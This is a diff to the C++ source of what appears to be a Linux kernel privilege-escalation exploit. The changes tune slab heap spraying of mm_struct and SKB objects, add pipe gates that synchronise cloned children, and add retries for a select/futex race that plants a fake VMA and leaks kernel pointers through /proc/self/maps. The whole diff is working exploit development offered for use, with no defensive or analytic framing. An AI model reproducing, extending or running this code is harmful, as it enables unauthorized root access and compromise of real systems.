@@ -71,8 +71,8 @@ namespace {
      * freshly discarded mm_struct slab can otherwise sit behind other order-3
      * frees, or have coalesced into a higher-order block; filling many
      * identical SKBs makes the target page's payload deterministic again. */
-    constexpr size_t kReclaimMsgsTarget = 400;
-    constexpr size_t kReclaimSocketPairs = 16;
+    constexpr size_t kReclaimMsgsTarget = 1400;
+    constexpr size_t kReclaimSocketPairs = 32;
 
     constexpr uint64_t kMapMagic1 = 0x1111222233334444ULL;
     constexpr uint64_t kMapMagic2 = 0x5555666677778888ULL;
@@ -108,6 +108,8 @@ namespace {
 
     HeapState g_heap;
     uintptr_t g_leak_owner_mm = 0;
+    int32_t g_leak_start_read = -1;
+    int32_t g_leak_start_write = -1;
     int32_t g_leak_gate_read = -1;
     int32_t g_leak_gate_write = -1;
     lsprivilege::kernelsnitch::kernelsnitch_shared_state *g_ks_for_child = nullptr;
@@ -144,8 +146,12 @@ namespace {
     }
 
     pid_t clone_worker_child() {
+        /* Share the parent's files/fs tables: these placeholders never open or
+         * close descriptors, and avoiding dup_fd() keeps each clone fast and
+         * non-sleeping while the target mm_struct slab is being filled. */
         const pid_t child = static_cast<pid_t>(
-            SYSCHK(syscall(SYS_clone, SIGCHLD, nullptr, nullptr, nullptr, 0)));
+            SYSCHK(syscall(SYS_clone, SIGCHLD | CLONE_FILES | CLONE_FS,
+                           nullptr, nullptr, nullptr, 0)));
         if (child == 0) {
             SYSCHK(prctl(PR_SET_PDEATHSIG, SIGKILL));
             if (getppid() == 1) _exit(0);
@@ -165,7 +171,14 @@ namespace {
         const pid_t child = static_cast<pid_t>(
             SYSCHK(syscall(SYS_clone, SIGCHLD, nullptr, nullptr, nullptr, 0)));
         if (child == 0) {
+            if (g_leak_start_write >= 0) close(g_leak_start_write);
             if (g_leak_gate_write >= 0) close(g_leak_gate_write);
+            if (g_leak_start_read >= 0) {
+                char c = 0;
+                while (read(g_leak_start_read, &c, 1) < 0 && errno == EINTR) {
+                }
+                close(g_leak_start_read);
+            }
             if (g_ks_for_child) {
                 lsprivilege::kernelsnitch::context_find_collisions(g_ks_for_child);
             }
@@ -298,7 +311,7 @@ namespace {
     int32_t make_pool_socketpair() {
         int32_t sv[2] = {-1, -1};
         if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) != 0) return -1;
-        int32_t sndbuf = 1 << 20;
+        int32_t sndbuf = 4 << 20;
         (void) setsockopt(sv[0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
         for (int32_t i = 0; i < 2; i++) {
             const int32_t fl = fcntl(sv[i], F_GETFL, 0);
@@ -364,10 +377,10 @@ namespace {
         };
         /* 4K SKB linear heads: one object per socket per round keeps each
          * 8-object slab pinned by half the peers. */
-        warm_group(3712, 120, 1);
+        warm_group(3712, 350, 1);
         /* 1K second-chunk heads: four objects per socket per round fills each
          * 32-object slab evenly across the eight peers. */
-        warm_group(384, 30, 4);
+        warm_group(384, 85, 4);
     }
 
     void create_reclaim_pool() {
@@ -680,26 +693,61 @@ namespace {
         pr_info("[select-spray] mm spray + kernelsnitch ready (cpu=%d table=%zu collisions=%zu) +%lldms\n",
                 cpu_count, ks->futex_hash_table_size, ks->collisions, elapsed_ms());
 
-        allocate_pinned_memfds(pre_count, g_heap.pre_memfds);
-        int32_t gate[2] = {-1, -1};
-        if (pipe(gate) != 0) {
+        int32_t start_gate[2] = {-1, -1};
+        int32_t exit_gate[2] = {-1, -1};
+        if (pipe(start_gate) != 0 || pipe(exit_gate) != 0) {
+            if (start_gate[0] >= 0) close(start_gate[0]);
+            if (start_gate[1] >= 0) close(start_gate[1]);
+            if (exit_gate[0] >= 0) close(exit_gate[0]);
+            if (exit_gate[1] >= 0) close(exit_gate[1]);
             cleanup_heap_state(true);
             lsprivilege::kernelsnitch::context_destroy(ks);
             g_ks_for_child = nullptr;
             return 0;
         }
-        g_leak_gate_read = gate[0];
-        g_leak_gate_write = gate[1];
+        g_leak_start_read = start_gate[0];
+        g_leak_start_write = start_gate[1];
+        g_leak_gate_read = exit_gate[0];
+        g_leak_gate_write = exit_gate[1];
+        /* Fill the target slab with a single uninterrupted allocation burst.
+         * 35 pre children, the leak child, and 36 post children cover any
+         * 36-slot slab boundary around the leak child.  Opening memfds / reaping
+         * starts only after all 72 objects are allocated, so background
+         * allocations cannot land in the target slab. */
+        for (size_t i = 0; i < g_heap.pre_children.size(); i++)
+            g_heap.pre_children[i] = clone_worker_child();
         const pid_t leak_child = clone_leak_child();
+        for (size_t i = 0; i < g_heap.post_children.size(); i++)
+            g_heap.post_children[i] = clone_worker_child();
+        g_leak_start_read = -1;
+        g_leak_start_write = -1;
         g_leak_gate_read = -1;
         g_leak_gate_write = -1;
+        close(start_gate[0]);
+        close(exit_gate[0]);
+        for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
+            g_heap.pre_memfds[i] = open_proc_mem(g_heap.pre_children[i]);
+            (void) kill(g_heap.pre_children[i], SIGKILL);
+        }
         g_heap.leak_memfd = open_proc_mem(leak_child);
-        allocate_pinned_memfds(post_count, g_heap.post_memfds);
+        for (size_t i = 0; i < g_heap.post_children.size(); i++) {
+            g_heap.post_memfds[i] = open_proc_mem(g_heap.post_children[i]);
+            (void) kill(g_heap.post_children[i], SIGKILL);
+        }
+        for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
+            kill_and_reap_spin(g_heap.pre_children[i]);
+            g_heap.pre_children[i] = 0;
+        }
+        for (size_t i = 0; i < g_heap.post_children.size(); i++) {
+            kill_and_reap_spin(g_heap.post_children[i]);
+            g_heap.post_children[i] = 0;
+        }
         {
             const char release = 1;
-            (void) write(gate[1], &release, 1);
-            close(gate[1]);
-            close(gate[0]); /* child inherited a copy; parent read end unused */
+            (void) write(start_gate[1], &release, 1);
+            close(start_gate[1]);
+            (void) write(exit_gate[1], &release, 1);
+            close(exit_gate[1]);
         }
 
 
@@ -800,7 +848,7 @@ namespace {
         g_heap.reclaim_fd[1] = hi1;
         g_heap.active = true;
 
-        int32_t sndbuf = 1 << 20;
+        int32_t sndbuf = 4 << 20;
         setsockopt(g_heap.reclaim_fd[0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
         const int32_t fl = fcntl(g_heap.reclaim_fd[0], F_GETFL, 0);
         if (fl >= 0) fcntl(g_heap.reclaim_fd[0], F_SETFL, fl | O_NONBLOCK);
@@ -1065,6 +1113,15 @@ namespace {
         return ok;
     }
 
+    bool join_select_race_workers(session::ExploitSession &session) {
+        race::PiRace &race = session.race;
+        int32_t error = 0;
+        if (race.waiter_owner.joinable()) error |= race.waiter_owner.join();
+        if (race.owner_owner.joinable()) error |= race.owner_owner.join();
+        if (race.consumer_owner.joinable()) error |= race.consumer_owner.join();
+        return error == 0;
+    }
+
     bool leak_current_mm(uintptr_t *mm_out) {
         int32_t cpu_count = static_cast<int32_t>(sysconf(_SC_NPROCESSORS_ONLN));
         if (cpu_count <= 0) cpu_count = 1;
@@ -1092,7 +1149,8 @@ namespace {
         return true;
     }
 
-    bool read_maps_words(uint32_t *word0, uint32_t *word1) {
+    bool read_maps_words(uint32_t *word0, uint32_t *word1,
+                         bool *looks_unmodified = nullptr) {
         char buf[1024]{};
         support::UniqueFd fd(open("/proc/self/maps", O_RDONLY | O_CLOEXEC));
         if (!fd.valid()) {
@@ -1105,6 +1163,10 @@ namespace {
             return false;
         }
         buf[n] = 0;
+        if (looks_unmodified) {
+            *looks_unmodified = strstr(buf, "1111222233334444") == nullptr &&
+                    strstr(buf, "5555666677778888") == nullptr;
+        }
         auto parse_dev = [&](const char *magic, uint32_t *out) -> bool {
             const char *line = strstr(buf, magic);
             if (!line) return false;
@@ -1173,14 +1235,33 @@ namespace {
                 .fake_w0 = g_heap.fake_w0,
                 .fake_task = g_heap.fake_task,
             };
-            if (!run_select_race(session, pending, false)) {
-                pr_warning("leak child sigreturn write failed\n");
+            bool mapped = false;
+            for (int32_t attempt = 1; attempt <= 3; attempt++) {
+                if (!run_select_race(session, pending, false)) {
+                    pr_warning("leak child sigreturn write failed\n");
+                    goto out_ipc;
+                }
+                bool unmodified = false;
+                if (read_maps_words(&low, &high, &unmodified)) {
+                    mapped = true;
+                    break;
+                }
+                if (!unmodified) {
+                    pr_warning("leak child maps parse failed with fake VMA present\n");
+                    goto out_ipc;
+                }
+                pr_warning("leak child write attempt %d produced no fake VMA; retrying\n",
+                           attempt);
+                if (!join_select_race_workers(session)) {
+                    pr_warning("leak child race worker join failed\n");
+                    goto out_ipc;
+                }
+                usleep(20000);
+            }
+            if (!mapped) {
+                pr_warning("leak child sigreturn write exhausted retries\n");
                 goto out_ipc;
             }
-        }
-        if (!read_maps_words(&low, &high)) {
-            pr_warning("leak child maps parse failed\n");
-            goto out_ipc;
         }
         binfmt = static_cast<uint64_t>(low) |
                  (static_cast<uint64_t>(high) << 32);
